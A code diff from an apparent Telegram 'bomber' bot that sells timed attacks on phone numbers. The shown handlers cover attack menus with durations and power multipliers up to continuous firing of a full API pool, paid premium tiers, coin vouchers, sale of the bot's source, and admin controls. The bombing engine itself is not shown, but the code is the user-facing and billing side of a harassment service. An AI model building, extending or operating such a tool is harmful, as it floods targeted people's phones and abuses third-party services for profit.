 # ==========================================
-async def start(update, context):
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user = update.effective_user
     if not user:
         return
@@ -2812,58 +2769,77 @@ async def start(update, context):
         return
 
     bomber.user_states.pop(user.id, None)
+
     coins = bomber.db.get_coins(user.id)
     welcome_text = (
         f"👋 Welcome, <b>{user.first_name or 'User'}</b>!\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
-        "⚡ Fast, clean, structured control panel.\n"
+        "⚡ Fast, clean, and structured control panel.\n"
         f"🔌 Loaded APIs: <b>{len(ALL_APIS)}</b>\n"
         f"💰 Your Coins: <b>{coins}</b>\n"
-        f"📩 Support: {ADMIN_CONTACT}\n"
+        f"📩 Admin: {ADMIN_CONTACT}\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "Choose an action below:"
     )
 
     if update.callback_query:
-        await safe_edit(update.callback_query, welcome_text, main_inline_keyboard(user.id))
+        try:
+            await update.callback_query.edit_message_text(
+                welcome_text,
+                reply_markup=main_inline_keyboard(user.id),
+                parse_mode="HTML",
+            )
+        except Exception:
+            await update.callback_query.message.reply_text(
+                welcome_text,
+                reply_markup=main_inline_keyboard(user.id),
+                parse_mode="HTML",
+            )
     else:
-        await update.message.reply_text(welcome_text, reply_markup=main_reply_keyboard(user.id), parse_mode="HTML")
-        await update.message.reply_text("Quick Menu:", reply_markup=main_inline_keyboard(user.id))
+        await update.message.reply_text(
+            welcome_text,
+            reply_markup=main_reply_keyboard(user.id),
+            parse_mode="HTML",
+        )
+        await update.message.reply_text(
+            "Quick Menu:",
+            reply_markup=main_inline_keyboard(user.id),
+        )
 
 
-async def show_attack_menu(update, context):
+async def show_attack_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = update.effective_user.id
     if not await ensure_user_allowed(update, context):
         return
 
     is_prem = bomber.is_premium(user_id)
-    is_owner = bomber.is_admin(user_id)
-
     if is_prem:
-        max_dur = OWNER_MAX_DURATION if is_owner else PREMIUM_MAX_DURATION
         rows = [
             [
                 InlineKeyboardButton("15 Min", callback_data="dur_15"),
                 InlineKeyboardButton("30 Min", callback_data="dur_30"),
                 InlineKeyboardButton("60 Min", callback_data="dur_60"),
             ],
-            [InlineKeyboardButton(f"✏️ Custom Timer (1–{max_dur} Min)", callback_data="dur_custom")],
+            [InlineKeyboardButton(f"✏️ Custom Timer (1–{PREMIUM_DURATION} Min)", callback_data="dur_custom")],
             [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
         ]
         text = (
             "🚀 <b>LAUNCH ATTACK (PREMIUM MODE)</b>\n"
             "━━━━━━━━━━━━━━━━━━━━\n"
-            f"Max duration for you: <b>{max_dur} minutes</b>\n"
-            "Select a preset or enter custom timer.\n"
+            f"Max duration: <b>{PREMIUM_DURATION} minutes</b>\n"
+            "Select a preset duration or enter a custom timer in minutes.\n"
             "Next: choose your ⚡ power multiplier."
         )
     else:
         coins = bomber.db.get_coins(user_id)
         cost = NORMAL_DURATION * COIN_COST_PER_MINUTE
         rows = [
-            [InlineKeyboardButton(
-                f"⏱ {NORMAL_DURATION} Min ({cost} coins)",
-                callback_data=f"dur_{NORMAL_DURATION}")],
+            [
+                InlineKeyboardButton(
+                    f"⏱ {NORMAL_DURATION} Min ({cost} coins)",
+                    callback_data=f"dur_{NORMAL_DURATION}",
+                )
+            ],
             [InlineKeyboardButton("💼 Earn Coins", callback_data="menu_wallet")],
             [InlineKeyboardButton("💎 Upgrade for Custom Timer", callback_data="menu_premium")],
             [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
@@ -2874,24 +2850,28 @@ async def show_attack_menu(update, context):
             f"⏱ Max Duration: <b>{NORMAL_DURATION} minutes</b>\n"
             f"💵 Attack Cost: <b>{cost} coins</b> ({COIN_COST_PER_MINUTE}/min)\n"
             f"💰 Your Balance: <b>{coins} coins</b>\n"
-            f"⚡ API Power: <b>50%</b>"
+            f"⚡ API Power: <b>50%</b>\n"
+            "━━━━━━━━━━━━━━━━━━━━"
         )
 
     markup = InlineKeyboardMarkup(rows)
     if update.callback_query:
-        await safe_edit(update.callback_query, text, markup)
+        try:
+            await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+        except Exception:
+            await update.callback_query.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
     else:
         await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
 
 
-async def show_power_menu(update, context, duration):
+async def show_power_menu(update: Update, context: ContextTypes.DEFAULT_TYPE, duration: int):
     user_id = update.effective_user.id
-    allowed = bomber.get_allowed_powers(user_id)
+    allowed = bomber.get_allowed_power_modes(user_id)
 
     rows = []
-    for key in allowed:
-        cfg = POWER_MODES[key]
-        rows.append([InlineKeyboardButton(cfg["label"], callback_data=f"power_{key}")])
+    for mode in allowed:
+        cfg = POWER_MODES[mode]
+        rows.append([InlineKeyboardButton(cfg["label"], callback_data=f"power_{mode}")])
     rows.append([InlineKeyboardButton("⬅️ Back", callback_data="menu_attack")])
 
     text = (
@@ -2899,105 +2879,140 @@ async def show_power_menu(update, context, duration):
         "━━━━━━━━━━━━━━━━━━━━\n"
         f"⏱ <b>Duration:</b> {duration} minutes\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
+        "• <b>100%</b> — Standard rate (1× per API/cycle)\n"
     )
-    for key in allowed:
-        cfg = POWER_MODES[key]
-        desc = {
-            "100": "Standard rate (1× per API/cycle)",
-            "200": "2× requests per API/cycle",
-            "300": "3× requests per API/cycle",
-            "max": "3× + continuous (no sleep) — Owner only",
-        }[key]
-        text += f"• <b>{cfg['label']}</b> — {desc}\n"
+    if "200" in allowed:
+        text += "• <b>200%</b> — 2× requests per API/cycle\n"
+    if "300" in allowed:
+        text += "• <b>300%</b> — 3× requests per API/cycle\n"
+    if "max" in allowed:
+        text += "• <b>🔥 OWNER MAX</b> — 3× + continuous (no sleep between cycles)\n"
+    text += "\n<i>All modes fire the full API pool (Premium).</i>"
 
     markup = InlineKeyboardMarkup(rows)
     if update.callback_query:
-        await safe_edit(update.callback_query, text, markup)
+        try:
+            await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+        except Exception:
+            await update.callback_query.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
     else:
         await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
 
 
-async def show_premium_menu(update, context):
+async def show_premium_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not await ensure_user_allowed(update, context):
         return
-    p10 = bomber.db.get_setting("price_10day", "₹50")
-    p30 = bomber.db.get_setting("price_30day", "₹150")
-    p365 = bomber.db.get_setting("price_365day", "₹500")
-    psrc = bomber.db.get_setting("price_bot_src", "₹2000")
 
-    rows = [
-        [
-            InlineKeyboardButton(f"🔥 10d ({p10})", callback_data="pkg_10"),
-            InlineKeyboardButton(f"⚡ 30d ({p30})", callback_data="pkg_30"),
-        ],
-        [InlineKeyboardButton(f"☢️ 365d ({p365})", callback_data="pkg_365")],
-        [InlineKeyboardButton(f"💻 BUY BOT SRC ({psrc})", callback_data="buy_bot_src")],
-        [InlineKeyboardButton("🎁 Earn Free Premium via Referral", callback_data="menu_referral")],
-        [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
-    ]
+    rows = []
+    # Packages
+    pkg_buttons = []
+    for key, pkg in PURCHASE_CATALOG.items():
+        if pkg.get("days", 0) > 0:
+            pkg_buttons.append(
+                InlineKeyboardButton(
+                    f"{pkg['name']} ({bomber.db.get_price(key)})",
+                    callback_data=f"pkg_{key}",
+                )
+            )
+    # 2 per row
+    for i in range(0, len(pkg_buttons), 2):
+        rows.append(pkg_buttons[i:i + 2])
+
+    # Source code purchase
+    rows.append([
+        InlineKeyboardButton(
+            f"💻 Buy Bot Source ({bomber.db.get_price('src')})",
+            callback_data="buy_src",
+        )
+    ])
+
+    rows.append([InlineKeyboardButton("🎁 Earn Free Premium via Referral", callback_data="menu_referral")])
+    rows.append([InlineKeyboardButton("⬅️ Back", callback_data="menu_home")])
+
     text = format_premium_plans_text()
     markup = InlineKeyboardMarkup(rows)
+
     if update.callback_query:
-        await safe_edit(update.callback_query, text, markup)
+        try:
+            await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+        except Exception:
+            await update.callback_query.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
     else:
         await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
 
 
-async def show_referral_info(update, context):
+async def show_referral_info(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user = update.effective_user
     if not await ensure_user_allowed(update, context):
         return
+
     bot_username = context.bot.username or "YourBot"
     ref_link = f"https://t.me/{bot_username}?start=ref_{user.id}"
     row = bomber.db.get_user(user.id)
     ref_count = row["referral_count"] if row else 0
+
     text = (
         "🎁 <b>REFERRAL PROGRAM</b>\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
-        f"• Reward: <b>+{REFERRAL_REWARD_HOURS} Hour Premium</b> per referral\n"
+        f"• Reward: <b>+{REFERRAL_REWARD_HOURS} Hour Premium</b> per 1 referral\n"
         f"• Your Referrals: <b>{ref_count}</b>\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
-        f"🔗 <b>Your Invite Link:</b>\n<code>{ref_link}</code>\n"
-        f"📩 Support: {ADMIN_CONTACT}"
+        f"🔗 <b>Your Invite Link:</b>\n<code>{ref_link}</code>"
     )
     markup = InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Back", callback_data="menu_home")]])
+
     if update.callback_query:
-        await safe_edit(update.callback_query, text, markup)
+        try:
+            await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+        except Exception:
+            await update.callback_query.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
     else:
         await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
 
 
-async def show_account_info(update, context):
+async def show_account_info(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user = update.effective_user
     if not await ensure_user_allowed(update, context):
         return
+
     text = format_account_text(user)
     markup = InlineKeyboardMarkup([
-        [InlineKeyboardButton("💼 Wallet", callback_data="menu_wallet"),
-         InlineKeyboardButton("💎 Shop", callback_data="menu_premium")],
-        [InlineKeyboardButton("🎁 Referrals", callback_data="menu_referral")],
+        [
+            InlineKeyboardButton("💼 Wallet", callback_data="menu_wallet"),
+            InlineKeyboardButton("💎 Plans", callback_data="menu_premium"),
+        ],
+        [
+            InlineKeyboardButton("🎁 Referrals", callback_data="menu_referral"),
+        ],
         [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
     ])
+
     if update.callback_query:
-        await safe_edit(update.callback_query, text, markup)
+        try:
+            await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+        except Exception:
+            await update.callback_query.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
     else:
         await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
 
 
-async def show_wallet_menu(update, context):
+async def show_wallet_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user = update.effective_user
     if not await ensure_user_allowed(update, context):
         return
+
     user_id = user.id
     coins = bomber.db.get_coins(user_id)
     can_gift = bomber.db.can_claim_daily_gift(user_id)
     gift_status = "✅ Available" if can_gift else "⏳ Claimed today"
     is_prem = bomber.is_premium(user_id)
+
     cost_line = (
         "• 💎 Premium: attacks are <b>FREE</b>\n"
         if is_prem
         else f"• 🆓 Normal: <b>{COIN_COST_PER_MINUTE} coins/minute</b>\n"
     )
+
     text = (
         "💼 <b>WALLET & COINS</b>\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
@@ -3006,35 +3021,60 @@ async def show_wallet_menu(update, context):
         "━━━━━━━━━━━━━━━━━━━━\n"
         f"{cost_line}"
         "• 🎟 Redeem vouchers from admin to earn coins\n"
-        f"📩 Support: {ADMIN_CONTACT}\n"
+        "━━━━━━━━━━━━━━━━━━━━"
     )
+
     rows = [
         [InlineKeyboardButton(f"🎁 Claim Daily Gift (+{DAILY_GIFT_COINS})", callback_data="wallet_daily_gift")],
         [InlineKeyboardButton("🎟 Redeem Voucher", callback_data="wallet_redeem_voucher")],
         [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
     ]
     markup = InlineKeyboardMarkup(rows)
+
     if update.callback_query:
-        await safe_edit(update.callback_query, text, markup)
+        try:
+            await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+        except Exception:
+            await update.callback_query.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
     else:
         await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
 
 
-async def stop_command(update, context):
+async def stop_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not await ensure_user_allowed(update, context):
         return
     msg = await bomber.stop_bombing(update.effective_user.id)
     await update.message.reply_text(msg, parse_mode="HTML")
 
 
-async def redeem_cmd(update, context):
+async def ping_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not await ensure_user_allowed(update, context):
+        return
+    t0 = time.time()
+    msg = await update.message.reply_text("🏓 Pinging...")
+    latency_ms = (time.time() - t0) * 1000
+    await msg.edit_text(
+        f"🏓 <b>Pong!</b>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"⚡ <b>Bot Latency:</b> {latency_ms:.0f} ms\n"
+        f"🕒 <b>Timestamp:</b> {datetime.now().strftime('%H:%M:%S')}",
+        parse_mode="HTML",
+    )
+
+
+async def redeem_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not await ensure_user_allowed(update, context):
         return
     if not context.args:
-        await update.message.reply_text("Usage: <code>/redeem &lt;voucher_code&gt;</code>", parse_mode="HTML")
+        await update.message.reply_text(
+            "Usage: <code>/redeem &lt;voucher_code&gt;</code>",
+            parse_mode="HTML",
+        )
         return
+
     code = context.args[0].strip().upper()
     result = bomber.db.redeem_voucher(code, update.effective_user.id)
+
     if "error" in result:
         error_msgs = {
             "not_found": "❌ Voucher code not found.",
@@ -3044,6 +3084,7 @@ async def redeem_cmd(update, context):
         }
         await update.message.reply_text(error_msgs.get(result["error"], "❌ Invalid voucher."))
         return
+
     new_bal = bomber.db.get_coins(update.effective_user.id)
     await update.message.reply_text(
         f"✅ <b>Voucher Redeemed!</b>\n"
@@ -3055,134 +3096,89 @@ async def redeem_cmd(update, context):
     )
 
 
-async def wallet_cmd(update, context):
+async def wallet_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await show_wallet_menu(update, context)
 
 
-# ============ REAL PING HELPERS ============
-async def _measure_ping(context, samples: int = 3):
-    """Measure real Telegram API round-trip latency + DB latency."""
-    tg_timings = []
-    for _ in range(samples):
-        try:
-            t0 = time.perf_counter()
-            await context.bot.get_me()      # real Telegram API call
-            tg_timings.append((time.perf_counter() - t0) * 1000)
-        except Exception as e:
-            logger.debug("Telegram ping failed: %s", e)
-        await asyncio.sleep(0.1)
-
-    db_timings = []
-    for _ in range(samples):
-        t0 = time.perf_counter()
-        try:
-            bomber.db.get_stats()           # representative DB read
-        except Exception:
-            pass
-        db_timings.append((time.perf_counter() - t0) * 1000)
-        await asyncio.sleep(0.05)
-
-    def _summ(arr):
-        if not arr:
-            return {"avg": 0.0, "min": 0.0, "max": 0.0}
-        return {"avg": sum(arr) / len(arr), "min": min(arr), "max": max(arr)}
-
-    return {"tg": _summ(tg_timings), "db": _summ(db_timings), "samples": samples}
-
-
-def _latency_quality(ms: float) -> str:
-    if ms <= 100:
-        return "🟢 Excellent"
-    if ms <= 300:
-        return "🟡 Good"
-    if ms <= 700:
-        return "🟠 Fair"
-    return "🔴 Poor"
-
-
-def _format_ping_text(stats) -> str:
-    tg = stats["tg"]
-    db = stats["db"]
-    quality = _latency_quality(tg["avg"])
-    return (
-        "🏓 <b>PONG!</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "📡 <b>Telegram API Latency:</b>\n"
-        f"   • Average : <b>{tg['avg']:.1f} ms</b>\n"
-        f"   • Min / Max : {tg['min']:.1f} / {tg['max']:.1f} ms\n"
-        f"   • Quality : {quality}\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"💾 <b>Database Latency:</b> <b>{db['avg']:.2f} ms</b> (avg)\n"
-        f"⚔️ <b>Active Attacks:</b> {len(bomber.active_attacks)}\n"
-        f"🛠 <b>Maintenance:</b> {'🟠 ON' if bomber.db.is_maintenance() else '🟢 OFF'}\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"<i>Based on {stats['samples']} samples per metric</i>"
-    )
-
-
-async def ping_cmd(update, context):
-    user = update.effective_user
-    if not await ensure_user_allowed(update, context):
-        return
-    msg = await update.message.reply_text("🏓 Measuring real latency…")
-    stats = await _measure_ping(context, samples=3)
-    try:
-        await msg.edit_text(_format_ping_text(stats), parse_mode="HTML")
-    except Exception:
-        await update.message.reply_text(_format_ping_text(stats), parse_mode="HTML")
-
-
 # ==========================================
-# 🛡️ ADMIN PANEL
+# 🛡️ ADMIN COMMANDS, ADMIN PANEL & DB SYNC
 # ==========================================
-def admin_panel_markup():
+def admin_panel_markup() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
-        [InlineKeyboardButton("⚔️ Active Attacks", callback_data="adm_active_attacks"),
-         InlineKeyboardButton("📊 Stats & Logs", callback_data="adm_stats")],
-        [InlineKeyboardButton("💎 Premium Users", callback_data="adm_premium_list"),
-         InlineKeyboardButton("🚫 Banned Users", callback_data="adm_banned_list")],
-        [InlineKeyboardButton("🛡 Protected Numbers", callback_data="adm_protect_menu"),
-         InlineKeyboardButton("📢 Force Channels", callback_data="adm_channels_menu")],
-        [InlineKeyboardButton("🎟 Voucher Manager", callback_data="adm_vouchers"),
-         InlineKeyboardButton("🪙 Give Coins", callback_data="adm_give_coins")],
-        [InlineKeyboardButton("💰 Prices & Shop Settings", callback_data="adm_prices"),
-         InlineKeyboardButton("⚡ Power Mode Settings", callback_data="adm_powers")],
-        [InlineKeyboardButton("🛠 Maintenance Mode", callback_data="adm_maintenance"),
-         InlineKeyboardButton("📣 Broadcast", callback_data="adm_broadcast")],
-        [InlineKeyboardButton("🔍 Check APIs", callback_data="adm_check_apis"),
-         InlineKeyboardButton("📥 Download DB (Report)", callback_data="adm_download_db")],
-        [InlineKeyboardButton("☁️ Backup DB Now", callback_data="adm_backup_now"),
-         InlineKeyboardButton("🗄 DB Sync Info", callback_data="adm_dbinfo")],
+        [
+            InlineKeyboardButton("📊 Stats & Logs", callback_data="adm_stats"),
+            InlineKeyboardButton("🛡 Protected Numbers", callback_data="adm_protect_menu"),
+        ],
+        [
+            InlineKeyboardButton("💎 Grant / Revoke VIP", callback_data="adm_vip_menu"),
+            InlineKeyboardButton("🔨 Ban / Unban User", callback_data="adm_ban_menu"),
+        ],
+        [
+            InlineKeyboardButton("🚀 Active Attacks", callback_data="adm_active_attacks"),
+            InlineKeyboardButton("🚫 Banned List", callback_data="adm_banned_list"),
+        ],
+        [
+            InlineKeyboardButton("💎 Premium List", callback_data="adm_premium_list"),
+            InlineKeyboardButton("⚡ Power Modes", callback_data="adm_power_menu"),
+        ],
+        [
+            InlineKeyboardButton("📢 Force Channels", callback_data="adm_channels_menu"),
+            InlineKeyboardButton("📣 Broadcast", callback_data="adm_broadcast"),
+        ],
+        [
+            InlineKeyboardButton("🎟 Voucher Manager", callback_data="adm_vouchers"),
+            InlineKeyboardButton("🪙 Give Coins", callback_data="adm_give_coins"),
+        ],
+        [
+            InlineKeyboardButton("💰 Set Prices", callback_data="adm_prices"),
+            InlineKeyboardButton("🔍 Check APIs", callback_data="adm_check_apis"),
+        ],
+        [
+            InlineKeyboardButton("🛠 Maintenance", callback_data="adm_maintenance"),
+            InlineKeyboardButton("📥 Export DB (.txt)", callback_data="adm_export_db"),
+        ],
+        [
+            InlineKeyboardButton("☁️ Backup DB Now", callback_data="adm_backup_now"),
+            InlineKeyboardButton("🗄 DB Sync Info", callback_data="adm_dbinfo"),
+        ],
         [InlineKeyboardButton("⬅️ Main Menu", callback_data="menu_home")],
     ])
 
 
-async def open_admin_panel(update, context):
+async def open_admin_panel(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = update.effective_user.id
     if not bomber.is_admin(user_id):
         return
+
     stats = bomber.db.get_stats()
     sync_status = "✅ Active" if hosting.is_active() else "⚠️ Off"
-    maint_status = "🟠 ON" if bomber.db.is_maintenance() else "🟢 OFF"
+    maint_status = "🛠 ON" if bomber.db.is_maintenance() else "🟢 OFF"
+    active = len(bomber.active_attacks)
+
     text = (
         "🛠 <b>ADMIN CONTROL PANEL</b>\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         f"👥 Users: <b>{stats['total_users']}</b>  |  💎 VIP: <b>{stats['active_premium']}</b>\n"
         f"🚫 Banned: <b>{stats['banned_users']}</b>  |  🛡 Protected: <b>{stats['protected_count']}</b>\n"
         f"📢 Channels: <b>{stats['channels_count']}</b>  |  🎯 Attacks: <b>{stats['total_attacks']}</b>\n"
-        f"🪙 Coins: <b>{stats['total_coins']}</b>  |  🎟 Vouchers: <b>{stats['voucher_count']}</b>\n"
-        f"⚔️ Active now: <b>{len(bomber.active_attacks)}</b>  |  Maintenance: <b>{maint_status}</b>\n"
-        f"☁️ Sync: <b>{sync_status}</b> (Pushes: <b>{hosting._state['pushes']}</b>)\n"
-        "━━━━━━━━━━━━━━━━━━━━"
+        f"🪙 Total Coins: <b>{stats['total_coins']}</b>  |  🎟 Vouchers: <b>{stats['voucher_count']}</b>\n"
+        f"🚀 Active Attacks: <b>{active}</b>  |  🛠 Maintenance: <b>{maint_status}</b>\n"
+        f"☁️ GitHub DB Sync: <b>{sync_status}</b> (Pushes: <b>{hosting._state['pushes']}</b>)\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"📩 {ADMIN_CONTACT}"
     )
     markup = admin_panel_markup()
+
     if update.callback_query:
-        await safe_edit(update.callback_query, text, markup)
+        try:
+            await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+        except Exception:
+            await update.callback_query.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
     else:
         await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
 
 
-async def backup_cmd(update, context):
+async def backup_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     status_msg = await update.message.reply_text("⏳ Taking SQLite snapshot and pushing to GitHub...")
@@ -3191,7 +3187,7 @@ async def backup_cmd(update, context):
     await status_msg.edit_text(f"{prefix} <b>GitHub Backup</b>\n{details}", parse_mode="HTML")
 
 
-async def dbinfo_cmd(update, context):
+async def dbinfo_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     local_kb = round(os.path.getsize(DB_NAME) / 1024, 2) if os.path.exists(DB_NAME) else 0
@@ -3214,27 +3210,30 @@ async def dbinfo_cmd(update, context):
     await update.message.reply_text(text, parse_mode="HTML")
 
 
-async def protect_cmd(update, context):
+async def protect_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     if not context.args:
         await update.message.reply_text("Usage: <code>/protect 9876543210 [reason]</code>", parse_mode="HTML")
         return
+
     phone = context.args[0].strip()
     if not phone.isdigit() or len(phone) != 10:
         await update.message.reply_text("❌ Enter a valid 10-digit Indian phone number.")
         return
+
     reason = " ".join(context.args[1:]).strip() or "Protected by Admin"
     bomber.db.protect_number(phone, update.effective_user.id, reason)
     await update.message.reply_text(f"🛡️ Number <code>+91 {phone}</code> is now <b>PROTECTED</b>.", parse_mode="HTML")
 
 
-async def unprotect_cmd(update, context):
+async def unprotect_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     if not context.args:
         await update.message.reply_text("Usage: <code>/unprotect 9876543210</code>", parse_mode="HTML")
         return
+
     phone = context.args[0].strip()
     removed = bomber.db.unprotect_number(phone, update.effective_user.id)
     if removed:
@@ -3243,7 +3242,7 @@ async def unprotect_cmd(update, context):
         await update.message.reply_text("ℹ️ That number was not in the protected list.")
 
 
-async def protected_list_cmd(update, context):
+async def protected_list_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     rows = bomber.db.get_protected_numbers()
@@ -3256,12 +3255,13 @@ async def protected_list_cmd(update, context):
     await update.message.reply_text("\n".join(lines), parse_mode="HTML")
 
 
-async def grant_vip_cmd(update, context):
+async def grant_vip_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     if len(context.args) < 2 or not context.args[0].isdigit() or not context.args[1].isdigit():
         await update.message.reply_text("Usage: <code>/grant &lt;user_id&gt; &lt;days&gt;</code>", parse_mode="HTML")
         return
+
     target_id = int(context.args[0])
     days = int(context.args[1])
     exp = bomber.db.set_premium_days(target_id, days, extend=True)
@@ -3272,23 +3272,25 @@ async def grant_vip_cmd(update, context):
     )
 
 
-async def revoke_vip_cmd(update, context):
+async def revoke_vip_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     if not context.args or not context.args[0].isdigit():
         await update.message.reply_text("Usage: <code>/revoke &lt;user_id&gt;</code>", parse_mode="HTML")
         return
+
     target_id = int(context.args[0])
     bomber.db.revoke_premium(target_id)
     await update.message.reply_text(f"🗑 Revoked Premium access from <code>{target_id}</code>.", parse_mode="HTML")
 
 
-async def ban_cmd(update, context):
+async def ban_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     if not context.args or not context.args[0].isdigit():
         await update.message.reply_text("Usage: <code>/ban &lt;user_id&gt;</code>", parse_mode="HTML")
         return
+
     target_id = int(context.args[0])
     if target_id == ADMIN_ID:
         await update.message.reply_text("❌ Cannot ban the primary admin.")
@@ -3297,27 +3299,24 @@ async def ban_cmd(update, context):
     await update.message.reply_text(f"🔨 Banned user <code>{target_id}</code>.", parse_mode="HTML")
 
 
-async def unban_cmd(update, context):
+async def unban_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     if not context.args or not context.args[0].isdigit():
         await update.message.reply_text("Usage: <code>/unban &lt;user_id&gt;</code>", parse_mode="HTML")
         return
+
     target_id = int(context.args[0])
     bomber.db.set_ban_status(target_id, False)
     await update.message.reply_text(f"✅ Unbanned user <code>{target_id}</code>.", parse_mode="HTML")
 
 
-async def add_channel_cmd(update, context):
+async def add_channel_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     if not context.args:
         await update.message.reply_text(
-            "Usage:\n"
-            "<code>/addchannel @ChannelUsername</code>\n"
-            "<code>/addchannel -1001234567890 https://t.me/+InviteHash</code>\n"
-            "⚠️ For private groups/channels you MUST provide an invite link, "
-            "or make the bot an admin so it can generate one.",
+            "Usage: <code>/addchannel &lt;@channel or -100xxxx&gt; [https://t.me/...]</code>",
             parse_mode="HTML",
         )
         return
@@ -3325,56 +3324,45 @@ async def add_channel_cmd(update, context):
     chat_id = context.args[0].strip()
     invite_link = context.args[1].strip() if len(context.args) > 1 else ""
     title = chat_id
-    extra_note = ""
-
     try:
         lookup = int(chat_id) if chat_id.lstrip("-").isdigit() else chat_id
         chat_obj = await context.bot.get_chat(lookup)
         title = chat_obj.title or chat_id
-        if not invite_link:
-            if chat_obj.username:
-                invite_link = f"https://t.me/{chat_obj.username}"
-            else:
-                try:
-                    exported = await context.bot.export_chat_invite_link(lookup)
-                    invite_link = exported
-                except Exception as ex:
-                    extra_note = (
-                        f"\n⚠️ Could not auto-generate invite link: <code>{ex}</code>\n"
-                        f"Add manually: <code>/addchannel {chat_id} https://t.me/+xxxxx</code>"
-                    )
-    except Exception as ex:
-        extra_note = f"\n⚠️ Could not access chat: <code>{ex}</code>\nSaved anyway with given info."
+        if not invite_link and getattr(chat_obj, "username", None):
+            invite_link = f"https://t.me/{chat_obj.username}"
+    except Exception:
+        pass
 
     bomber.db.add_force_channel(chat_id, title=title, invite_link=invite_link)
-    msg = f"📢 Added force-join channel: <b>{title}</b> (<code>{chat_id}</code>)"
-    if invite_link:
-        msg += f"\n🔗 Link: {invite_link}"
-    msg += extra_note
-    await update.message.reply_text(msg, parse_mode="HTML")
+    await update.message.reply_text(
+        f"📢 Added force-join: <b>{title}</b> (<code>{chat_id}</code>)",
+        parse_mode="HTML",
+    )
 
 
-async def remove_channel_cmd(update, context):
+async def remove_channel_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     if not context.args:
-        await update.message.reply_text("Usage: <code>/remchannel @ChannelUsername</code>", parse_mode="HTML")
+        await update.message.reply_text("Usage: <code>/remchannel &lt;@channel or -100xxxx&gt;</code>", parse_mode="HTML")
         return
+
     chat_id = context.args[0].strip()
     removed = bomber.db.remove_force_channel(chat_id)
     if removed:
-        await update.message.reply_text(f"🗑 Removed force-join channel <code>{chat_id}</code>.", parse_mode="HTML")
+        await update.message.reply_text(f"🗑 Removed force-join <code>{chat_id}</code>.", parse_mode="HTML")
     else:
         await update.message.reply_text("ℹ️ Channel not found in force-join list.")
 
 
-async def logs_cmd(update, context):
+async def logs_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not bomber.is_admin(update.effective_user.id):
         return
     rows = bomber.db.get_recent_logs(20)
     if not rows:
         await update.message.reply_text("📜 No activity logs yet.")
         return
+
     lines = ["📜 <b>RECENT ACTIVITY LOGS</b>", "━━━━━━━━━━━━━━━━━━━━"]
     for r in rows:
         ts = str(r["created_at"])[11:19] if r["created_at"] else ""
